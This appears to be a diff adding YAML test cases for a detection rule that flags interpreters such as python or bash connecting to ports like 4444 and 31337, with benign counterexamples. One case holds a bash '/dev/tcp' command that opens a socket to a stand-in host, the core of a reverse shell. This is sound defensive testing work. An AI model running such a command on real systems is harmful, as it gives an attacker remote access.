@@ -1,0 +1,18 @@
+should_fire:
+  - name: python connects to 4444
+    events:
+      - exec: python3 /tmp/.x.py
+      - network: {remote: '203.0.113.7:4444'}
+  - name: bash connects to 31337
+    events:
+      - exec: bash -c 'exec 3<>/dev/tcp/203.0.113.7/31337'
+      - network: {remote: '203.0.113.7:31337'}
+should_not_fire:
+  - name: python connects to 443
+    events:
+      - exec: python3 -m pip install requests
+      - network: {remote: '151.101.0.223:443'}
+  - name: curl to 4444 is not an interpreter
+    events:
+      - exec: curl http://203.0.113.7:4444/
+      - network: {remote: '203.0.113.7:4444'}
